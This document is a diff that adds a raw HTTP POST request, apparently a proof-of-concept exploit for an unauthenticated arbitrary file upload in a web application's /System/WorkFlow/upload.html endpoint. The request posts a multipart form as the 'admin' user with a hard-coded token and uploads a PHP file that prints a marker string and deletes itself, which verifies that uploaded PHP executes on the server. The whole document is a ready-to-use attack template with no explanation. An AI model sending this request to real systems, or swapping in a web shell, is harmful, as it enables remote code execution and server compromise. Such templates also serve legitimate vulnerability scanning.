@@ -1,0 +1,32 @@
+POST /System/WorkFlow/upload.html?token=5117e82385cef4c12547fdd4c028b97a1-1 HTTP/1.1
+Host: 
+Accept: */*
+Accept-Encoding: gzip, deflate
+Connection: keep-alive
+Content-Length: 566
+Content-Type: multipart/form-data; boundary=vow8ojiofbpypwih3t3i
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/[REDACTED] Safari/537.36
+
+--vow8ojiofbpypwih3t3i
+Content-Disposition: form-data; name="userID"
+
+admin
+--vow8ojiofbpypwih3t3i
+Content-Disposition: form-data; name="fondsid"
+
+1
+--vow8ojiofbpypwih3t3i
+Content-Disposition: form-data; name="comid"
+
+1
+--vow8ojiofbpypwih3t3i
+Content-Disposition: form-data; name="token"
+
+affe447f075bac53a7e568e833391e67
+--vow8ojiofbpypwih3t3i
+Content-Disposition: form-data; name="Filedata"; filename="wizjbifuta.php"
+Content-Type: multipart/form-data
+
+
+<?php echo "2ccASC47CJ474cqTBuzA0q6FCAS";unlink(__FILE__); ?>
+--vow8ojiofbpypwih3t3i--
